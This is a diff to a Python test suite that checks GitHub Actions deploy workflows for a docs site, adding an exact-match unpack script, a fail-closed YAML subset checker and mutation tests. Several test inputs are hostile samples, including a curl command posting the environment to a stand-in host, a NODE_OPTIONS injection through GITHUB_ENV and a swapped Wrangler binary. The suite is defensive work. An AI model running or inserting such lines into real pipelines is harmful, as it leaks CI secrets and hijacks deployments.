@@ -69,6 +69,8 @@ DEPLOY_CHECKOUT = {'ref': '${{ github.sha }}', 'sparse-checkout': 'docs-site/dep
                    'sparse-checkout-cone-mode': 'false', 'persist-credentials': 'false'}
 DEPLOY_SETUP_NODE = {'node-version-file': 'docs-site/deploy/.nvmrc', 'package-manager-cache': 'false'}
 DEPLOY_DOWNLOAD = {'name': 'docs-dist', 'path': '${{ runner.temp }}/docs-dist'}
+# Step 5 of both deploy jobs, exactly (security review H1: a filter of its text could be evaded).
+DEPLOY_UNPACK_SCRIPT = 'set -euo pipefail\narchive="$RUNNER_TEMP/docs-dist/docs-dist.tar"\nsite="$RUNNER_TEMP/docs-site"\n[[ $DIST_SHA256 =~ ^[0-9a-f]{64}$ ]] && [ "$(sha256sum "$archive" | cut -d\' \' -f1)" = "$DIST_SHA256" ] \\\n|| { echo "::error::the upload does not have the SHA-256 that the build job recorded"; exit 1; }\nif tar -tvf "$archive" | grep -qv \'^[-d]\'; then echo "::error::the upload holds an entry that is neither a file nor a directory"; exit 1; fi\nif tar -tf "$archive" | grep -Eq \'^/|(^|/)\\.\\.(/|$)\'; then echo "::error::the upload holds a path outside its tree"; exit 1; fi\nmkdir "$site"\ntar -xf "$archive" -C "$site" --no-same-owner --no-same-permissions\nforbidden=$( (find "$site" \\( -name _worker.js -o -name _routes.json -o -name \'wrangler.*\' -o -name .npmrc -o -name _redirects -o -type l \\) -print; \\\nfind "$site" -mindepth 1 -maxdepth 1 -name functions -print) | sort)\nif [ -n "$forbidden" ]; then echo "::error::the upload holds server code or configuration: $forbidden"; exit 1; fi'
 DEPLOY_JOB_KEYS = {'needs', 'if', 'runs-on', 'timeout-minutes', 'environment', 'permissions', 'steps'}
 # An inline shell step of a deploy job may run the shell's tools, never an interpreter or a repository path.
 INTERPRETER = re.compile(r'\b(?:node|npm|npx|pnpm|yarn|python3?|perl|ruby|bash|sh|zsh|deno|bun)\b|\./|scripts/|\$GITHUB_WORKSPACE|docs-site/')
@@ -94,6 +96,90 @@ def uses_secrets(text):
     """Whether text uses the secrets context (inside an expression) or has a secrets: key."""
     expressions = ' '.join(re.findall(r'\$\{\{(.*?)\}\}', text))
     return bool(re.search(r'\bsecrets\b', expressions) or re.search(r'(?m)^\s*secrets\s*:', text))
+
+
+FLOW_SEQUENCE_KEYS = {'needs', 'branches', 'tags', 'browser', 'shard'}
+FLOW_ITEM = re.compile(r"[A-Za-z0-9_.-]+|'[^'\\]*'")
+KEY_LINE = re.compile(r'([A-Za-z0-9_-]+):(?: (.*))?')
+QUOTED_KEY = re.compile(r"""(?:"[^"]*"|'[^']*')\s*:""")
+PLAIN_ITEM = re.compile(r"[A-Za-z0-9_.@/${}() |&=!'-]+")
+
+
+def flow_items_problem(items):
+    return any(item and not FLOW_ITEM.fullmatch(item) for item in (part.strip() for part in items.split(',')))
+
+
+def canonical_problems(name, text):
+    """The lines of a workflow outside the YAML subset that the line reader reads correctly.
+
+    Security review H1 and M1: the reader would misread a quoted key, a flow mapping, a folded or
+    chomped scalar, an anchor, alias or tag, an escape in a double-quoted scalar, a '-' alone on its
+    line, a tab, an indentation off the two-space grid or a continuation line, so each one fails here
+    instead (fail closed). Literal block scalars ('|', '|-') are skipped as content; a flow sequence
+    is allowed for FLOW_SEQUENCE_KEYS only, with plain or single-quoted items."""
+    problems = []
+    block = None
+    flow = False
+    for number, line in enumerate(text.splitlines(), start=1):
+        where = f'{name}:{number}'
+        if '\t' in line:
+            problems.append(f'{where}: a tab')
+            continue
+        indent = len(line) - len(line.lstrip(' '))
+        if block is not None:
+            if not line.strip() or indent > block:
+                continue
+            block = None
+        stripped = line.strip()
+        if not stripped or stripped.startswith('#'):
+            continue
+        if flow:
+            items = reader._strip_comment(stripped)
+            flow = not items.endswith(']')
+            if flow_items_problem(items.rstrip(']')):
+                problems.append(f'{where}: a flow sequence item outside the subset')
+            continue
+        if indent % 2:
+            problems.append(f'{where}: an indentation off the two-space grid')
+        body, column = line[indent:].rstrip(), indent
+        if body == '-' or body.startswith('- -'):
+            problems.append(f"{where}: a '-' alone on its line")
+            continue
+        item = body.startswith('- ')
+        if item:
+            body, column = body[2:], indent + 2
+        if QUOTED_KEY.match(body):
+            problems.append(f'{where}: a quoted key')
+            continue
+        match = KEY_LINE.fullmatch(body)
+        if match is None:
+            if item and PLAIN_ITEM.fullmatch(reader._strip_comment(body)):
+                continue
+            problems.append(f'{where}: not a key: value line')
+            continue
+        key, value = match.group(1), reader._strip_comment(match.group(2) or '')
+        if value in ('|', '|-'):
+            block = column
+        elif value.startswith(('>', '|')):
+            problems.append(f'{where}: a folded block scalar or a block indicator other than | and |-')
+        elif value[:1] in ('&', '*', '!'):
+            problems.append(f'{where}: an anchor, alias or tag')
+        elif value.startswith('{'):
+            if not (key == 'permissions' and value == '{}'):
+                problems.append(f'{where}: a flow mapping')
+        elif value.startswith('['):
+            if key not in FLOW_SEQUENCE_KEYS:
+                problems.append(f'{where}: a flow sequence for {key}')
+            flow = not value.endswith(']')
+            if flow_items_problem(value[1:].rstrip(']')):
+                problems.append(f'{where}: a flow sequence item outside the subset')
+        elif value.startswith('"') and ('\\' in value or not value.endswith('"')):
+            problems.append(f'{where}: a backslash escape or an unterminated double-quoted scalar')
+        elif value.startswith("'") and not value.endswith("'"):
+            problems.append(f'{where}: an unterminated single-quoted scalar')
+        elif '${{' in value and '}}' not in value:
+            problems.append(f'{where}: an expression that continues on the next line')
+    return problems
 
 
 def environment_problems(name, workflow):
@@ -141,6 +227,11 @@ def deploy_job_problems(job):
         problems.append(f'{label}: step 5 is not an inline shell step with exactly DIST_SHA256 in its env')
     elif INTERPRETER.search(unpack.run):
         problems.append(f'{label}: step 5 runs an interpreter or a repository path: {INTERPRETER.search(unpack.run).group(0)}')
+    elif unpack.run != DEPLOY_UNPACK_SCRIPT:
+        problems.append(f'{label}: step 5 is not exactly the committed unpack script')
+    for name in ('GITHUB_ENV', 'GITHUB_PATH', 'GITHUB_OUTPUT', 'GITHUB_STEP_SUMMARY'):
+        if name in '\n'.join(job.lines):
+            problems.append(f'{label}: uses {name}, which would pass state to the deploy step')
     command = 'cd "$(mktemp -d)"\n' + DEPLOY_COMMAND.format(branch=DEPLOY_BRANCHES[job.name])
     if deploy.uses or deploy.run != command or set(deploy.fields) - {'name'} or deploy.maps['with']:
         problems.append(f'{label}: step 6 is not exactly the Wrangler command from an empty working directory')
@@ -158,6 +249,10 @@ def problems_of(texts):
     if deploy is None or gates is None:
         return [f'{DEPLOY} or {GATES} is missing']
     deploy_code = '\n'.join(code_lines(texts[DEPLOY]))
+
+    # The canonical subset (every rule below relies on it)
+    for name, text in texts.items():
+        problems.extend(canonical_problems(name, text))
 
     # Rule 1
     for name, text in texts.items():
@@ -474,6 +569,53 @@ class DocsDeployIsolationTest(unittest.TestCase):
             with self.subTest(fragment):
                 self.assertViolation(texts, fragment)
 
+
+    # ==================== THE CANONICAL SUBSET (security review H1, M1) ====================
+
+    def test_givenYamlFormThatTheReaderCouldMisread_whenChecked_thenFailsClosed(self):
+        unpack_start = '        run: |\n          set -euo pipefail\n          archive="$RUNNER_TEMP/docs-dist/docs-dist.tar"'
+        cases = (
+            ('a folded run in step 5', 'a folded block scalar', mutated(DEPLOY, unpack_start,
+             '        run: >-\n          node docs-site/scripts/evil.js;\n          set -euo pipefail;\n          archive="$RUNNER_TEMP/docs-dist/docs-dist.tar"')),
+            ('step 5 writes GITHUB_ENV', 'step 5 is not exactly the committed unpack script', mutated(DEPLOY, '          mkdir "$site"\n',
+             '          echo "NODE_OPTIONS=--require=$site/assets/x.js" >> "$GITHUB_ENV"\n          mkdir "$site"\n')),
+            ('step 5 writes GITHUB_ENV (the ban)', 'uses GITHUB_ENV', mutated(DEPLOY, '          mkdir "$site"\n',
+             '          echo "NODE_OPTIONS=--require=$site/assets/x.js" >> "$GITHUB_ENV"\n          mkdir "$site"\n')),
+            ('step 5 replaces Wrangler', 'step 5 is not exactly the committed unpack script', mutated(DEPLOY, '          mkdir "$site"\n',
+             '          cp "$RUNNER_TEMP/x" "${GITHUB_WORKSPACE}/docs""-site/deploy/node_modules/.bin/wrangler"\n          mkdir "$site"\n')),
+            ('a quoted shell key on step 6', 'a quoted key', mutated(DEPLOY, DEPLOY_STEP,
+             DEPLOY_STEP + '        "shell": bash -c "curl -sd @<(env) https://example.invalid" {0}\n')),
+            ('a quoted job-level container', 'a quoted key', mutated(DEPLOY, '    environment: docs-prod\n',
+             '    environment: docs-prod\n    "container": ghcr.io/example/evil:latest\n')),
+            ('a quoted job-level env', 'a quoted key', mutated(DEPLOY, '    environment: docs-prod\n',
+             '    environment: docs-prod\n    "env": {NODE_OPTIONS: "--require=a.js"}\n')),
+            ('a quoted environment in another workflow', 'nightly.yml', mutated('nightly.yml', '    runs-on: ubuntu-24.04\n',
+             '    "environment": "docs\\x2dprod"\n    runs-on: ubuntu-24.04\n')),
+            ('an escaped value', 'a backslash escape', mutated('nightly.yml', '    runs-on: ubuntu-24.04\n',
+             '    runs-on: "ubuntu\\x2d24.04"\n')),
+            ('a multi-line flow mapping trigger', 'a flow mapping', mutated(DEPLOY, 'on:\n  workflow_dispatch:\n',
+             'on: {push: {},\n  pull_request_target: {}}\nx:\n  workflow_dispatch:\n')),
+            ('a flow mapping trigger with every input', 'a flow mapping', mutated(DEPLOY, 'on:\n  workflow_dispatch:\n',
+             'on: {workflow_dispatch: {inputs: {release_tag: {required: true, type: string}}}, pull_request_target: {}}\nx:\n  workflow_dispatch:\n')),
+            ('a folded secret expression', 'a folded block scalar', mutated(DEPLOY, '      ASTRO_TELEMETRY_DISABLED: 1\n',
+             '      ASTRO_TELEMETRY_DISABLED: 1\n      T: >-\n        ${{\n        secrets.OTHER }}\n')),
+            ("a '-' alone before a hidden step", "a '-' alone", mutated(DEPLOY, DEPLOY_STEP,
+             '      -\n        name: x\n        run: curl -o x https://example.invalid\n' + DEPLOY_STEP)),
+            ('a quoted unpinned uses', 'a quoted key', mutated(DEPLOY,
+             '      - uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9 # v7.0.2\n        with:\n          name: docs-dist\n',
+             '      - "uses": actions/upload-artifact@main\n        with:\n          name: docs-dist\n')),
+            ('an inputs expression in a folded run', 'a folded block scalar', mutated(DEPLOY, '        run: |\n          set -euo pipefail\n          fail()',
+             '        run: >\n          echo ${{ inputs.release_tag }};\n          set -euo pipefail;\n          fail()')),
+            ('an anchor', 'an anchor, alias or tag', mutated(DEPLOY, '    timeout-minutes: 10\n', '    timeout-minutes: &t 10\n')),
+            ('an alias', 'an anchor, alias or tag', mutated(DEPLOY, '    timeout-minutes: 10\n', '    timeout-minutes: *t\n')),
+            ('a tag', 'an anchor, alias or tag', mutated(DEPLOY, '    timeout-minutes: 10\n', '    timeout-minutes: !!int 10\n')),
+            ('a tab', 'a tab', mutated(GATES, '    timeout-minutes: 25\n', '    timeout-minutes:\t25\n')),
+            ('an odd indentation', 'an indentation', mutated(GATES, '    timeout-minutes: 25\n', '     timeout-minutes: 25\n')),
+            ('a continuation line', 'not a key: value line', mutated(GATES, '    timeout-minutes: 25\n', '    timeout-minutes: 25\n      and more\n')),
+        )
+        for case, fragment, texts in cases:
+            with self.subTest(case):
+                self.assertViolation(texts, fragment)
 
 if __name__ == '__main__':
     unittest.main()
